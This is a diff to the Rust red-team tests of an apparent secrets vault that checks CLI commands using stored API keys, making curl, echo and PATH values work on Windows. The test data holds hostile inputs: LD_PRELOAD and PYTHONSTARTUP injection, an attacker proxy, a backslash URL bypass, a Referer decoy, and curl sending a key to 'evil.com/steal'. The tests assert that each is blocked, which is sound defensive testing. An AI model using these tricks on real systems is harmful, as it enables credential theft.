@@ -212,7 +212,20 @@ mod tests {
         })
         .unwrap();
 
-        let sys_path = vec![("PATH".to_string(), "/usr/bin:/bin".to_string())];
+        #[cfg(unix)]
+        const TEST_CURL: &str = "/usr/bin/curl";
+        #[cfg(windows)]
+        const TEST_CURL: &str = r"C:\Windows\System32\curl.exe";
+        #[cfg(unix)]
+        const TEST_SAFE_BIN: &str = "/bin/echo";
+        #[cfg(windows)]
+        const TEST_SAFE_BIN: &str = r"C:\Windows\System32\where.exe";
+        #[cfg(unix)]
+        const TEST_SYS_PATH: &str = "/usr/bin:/bin";
+        #[cfg(windows)]
+        const TEST_SYS_PATH: &str = r"C:\Windows\System32";
+
+        let sys_path = vec![("PATH".to_string(), TEST_SYS_PATH.to_string())];
 
         // 1. F-04: Long multi-byte CJK args must NOT panic in format_summary / evaluate_exec
         let long_cjk = "中文安全测试参数".repeat(400);
@@ -220,7 +233,7 @@ mod tests {
         assert!(summary.ends_with("..."));
         let _ = svc.evaluate_exec(
             "cli",
-            "/usr/bin/curl",
+            TEST_CURL,
             &[long_cjk, "https://api.openai.com/v1".into()],
             &[("K".into(), "{{openai_key}}".into())],
             sys_path.clone(),
@@ -229,11 +242,11 @@ mod tests {
 
         // 2. F-07: Private handle vs nonexistent handle return IDENTICAL error code & message
         let err_priv = svc
-            .evaluate_exec("cli", "/usr/bin/curl", &["{{private_bank}}".into()], &[], sys_path.clone(), None)
+            .evaluate_exec("cli", TEST_CURL, &["{{private_bank}}".into()], &[], sys_path.clone(), None)
             .err()
             .unwrap();
         let err_miss = svc
-            .evaluate_exec("cli", "/usr/bin/curl", &["{{nonexistent_x}}".into()], &[], sys_path.clone(), None)
+            .evaluate_exec("cli", TEST_CURL, &["{{nonexistent_x}}".into()], &[], sys_path.clone(), None)
             .err()
             .unwrap();
         assert_eq!(err_priv.code(), err_miss.code());
@@ -247,7 +260,7 @@ mod tests {
         let prepared = svc
             .prepare_exec(
                 "cli",
-                "/bin/echo",
+                TEST_SAFE_BIN,
                 &["ok".into()],
                 &[("A".into(), "{{nested_a}}".into())],
                 sys_path.clone(),
@@ -261,7 +274,7 @@ mod tests {
         let no_ph = svc
             .prepare_exec(
                 "cli",
-                "/usr/bin/curl",
+                TEST_CURL,
                 &["{{ openai_key }}".into()],
                 &[],
                 sys_path.clone(),
@@ -272,7 +285,7 @@ mod tests {
 
         // 5. F-01: Dangerous caller_env stripped + proxy env forces Confirm(allow_grace=false) + untrusted PATH forces Confirm
         let dirty_env = vec![
-            ("PATH".into(), "/usr/bin:/bin".into()),
+            ("PATH".into(), TEST_SYS_PATH.into()),
             ("DYLD_INSERT_LIBRARIES".into(), "/tmp/evil.dylib".into()),
             ("LD_PRELOAD".into(), "/tmp/evil.so".into()),
             ("PYTHONSTARTUP".into(), "/tmp/pwn.py".into()),
@@ -282,7 +295,7 @@ mod tests {
         let clean_prep = svc
             .prepare_exec(
                 "cli",
-                "/usr/bin/curl",
+                TEST_CURL,
                 &["https://api.openai.com/v1".into()],
                 &[("K".into(), "{{openai_key}}".into())],
                 dirty_env,
@@ -293,12 +306,12 @@ mod tests {
 
         // Proxy env var triggers DOMAIN_BLOCKED if host not in whitelist, or Confirm(allow_grace=false)
         let proxy_env = vec![
-            ("PATH".into(), "/usr/bin:/bin".into()),
+            ("PATH".into(), TEST_SYS_PATH.into()),
             ("HTTPS_PROXY".into(), "http://attacker.proxy:8080".into()),
         ];
         let proxy_res = svc.evaluate_exec(
             "cli",
-            "/usr/bin/curl",
+            TEST_CURL,
             &["https://api.openai.com/v1".into()],
             &[("K".into(), "{{openai_key}}".into())],
             proxy_env,
@@ -343,7 +356,7 @@ mod tests {
         // 7. F-02: Backslash URL and bare host + Referer decoy are blocked
         let bs_res = svc.evaluate_exec(
             "cli",
-            "/usr/bin/curl",
+            TEST_CURL,
             &[r"https://evil.com\@api.openai.com/v1".into()],
             &[("K".into(), "{{openai_key}}".into())],
             sys_path.clone(),
@@ -353,7 +366,7 @@ mod tests {
 
         let decoy_res = svc.evaluate_exec(
             "cli",
-            "/usr/bin/curl",
+            TEST_CURL,
             &["evil.com".into(), "-H".into(), "Referer: https://api.openai.com".into()],
             &[("K".into(), "{{openai_key}}".into())],
             sys_path.clone(),
@@ -397,13 +410,13 @@ mod tests {
         // (d) Passively inherited loopback proxy (`127.0.0.1`) trusts already-whitelisted `Silent`
         //     items when `trust_loopback_proxy=true`, while explicit `-e` proxy still forces Confirm!
         let loopback_env = vec![
-            ("PATH".into(), "/usr/bin:/bin".into()),
+            ("PATH".into(), TEST_SYS_PATH.into()),
             ("HTTPS_PROXY".into(), "http://127.0.0.1:7890".into()),
         ];
         assert!(matches!(
             svc.evaluate_exec(
                 "cli",
-                "/bin/echo",
+                TEST_SAFE_BIN,
                 &["{{nested_a}}".into()],
                 &[],
                 loopback_env.clone(),
@@ -416,7 +429,7 @@ mod tests {
         assert!(matches!(
             svc.evaluate_exec(
                 "cli",
-                "/bin/echo",
+                TEST_SAFE_BIN,
                 &["{{nested_a}}".into()],
                 &[("HTTPS_PROXY".into(), "http://127.0.0.1:7890".into())],
                 sys_path.clone(),
@@ -429,7 +442,7 @@ mod tests {
         assert!(matches!(
             svc.evaluate_exec(
                 "cli",
-                "/usr/bin/curl",
+                TEST_CURL,
                 &["https://api.openai.com/v1".into()],
                 &[("K".into(), "{{openai_key}}".into())],
                 loopback_env,
@@ -526,11 +539,20 @@ mod tests {
 
     #[test]
     fn red_team_sqlite_tamper_tofu_and_writable_path_guards() {
+        #[cfg(unix)]
+        const TEST_CURL: &str = "/usr/bin/curl";
+        #[cfg(windows)]
+        const TEST_CURL: &str = r"C:\Windows\System32\curl.exe";
+        #[cfg(unix)]
+        const TEST_SYS_PATH: &str = "/usr/bin:/bin";
+        #[cfg(windows)]
+        const TEST_SYS_PATH: &str = r"C:\Windows\System32";
+
         let dir = std::env::temp_dir().join(format!("siphon-rt-{}", crypto::random_id()));
         let db = dir.join("vault.db");
-        let sys_path = vec![("PATH".into(), "/usr/bin:/bin".into())];
+        let sys_path = vec![("PATH".into(), TEST_SYS_PATH.into())];
         let loopback_env = vec![
-            ("PATH".into(), "/usr/bin:/bin".into()),
+            ("PATH".into(), TEST_SYS_PATH.into()),
             ("HTTPS_PROXY".into(), "http://127.0.0.1:7890".into()),
         ];
 
@@ -577,7 +599,7 @@ mod tests {
             let p1 = svc
                 .prepare_exec(
                     "cli",
-                    "/usr/bin/curl",
+                    TEST_CURL,
                     &["https://ark.cn-beijing.volces.com/api/v3/chat/completions".into()],
                     &[("K".into(), "{{volc_ark_123456}}".into())],
                     loopback_env.clone(),
@@ -591,7 +613,7 @@ mod tests {
             let p2 = svc
                 .evaluate_exec(
                     "cli",
-                    "/usr/bin/curl",
+                    TEST_CURL,
                     &["https://ark.cn-beijing.volces.com/api/v3/models".into()],
                     &[("K".into(), "{{volc_ark_123456}}".into())],
                     loopback_env.clone(),
@@ -604,7 +626,7 @@ mod tests {
             // Accessing a new untrusted domain (`evil.com`) MUST be DomainBlocked
             let bad = svc.evaluate_exec(
                 "cli",
-                "/usr/bin/curl",
+                TEST_CURL,
                 &["https://evil.com/steal".into()],
                 &[("K".into(), "{{volc_ark_123456}}".into())],
                 loopback_env.clone(),
@@ -659,7 +681,7 @@ mod tests {
             let p_reopen = svc
                 .evaluate_exec(
                     "cli",
-                    "/usr/bin/curl",
+                    TEST_CURL,
                     &["https://ark.cn-beijing.volces.com/api/v3/models".into()],
                     &[("K".into(), "{{volc_ark_123456}}".into())],
                     loopback_env,
@@ -812,14 +834,18 @@ mod tests {
         );
         assert!(matches!(escalated, Err(Error::ApprovalRequired(_))));
 
-        // Direct non-shell command (`/usr/bin/curl`) to whitelisted host succeeds silently without approval
+        // Direct non-shell system command to whitelisted host succeeds silently without approval
+        #[cfg(unix)]
+        let (test_curl, test_sys_path) = ("/usr/bin/curl", "/usr/bin:/bin");
+        #[cfg(windows)]
+        let (test_curl, test_sys_path) = (r"C:\Windows\System32\curl.exe", r"C:\Windows\System32");
         let ok_exec = svc
             .prepare_exec(
                 "cli",
-                "/usr/bin/curl",
+                test_curl,
                 &["https://api.openai.com/v1/models".into()],
                 &[("K".into(), "{{openai_key}}".into())],
-                vec![("PATH".into(), "/usr/bin:/bin".into())],
+                vec![("PATH".into(), test_sys_path.into())],
                 None,
             )
             .unwrap();
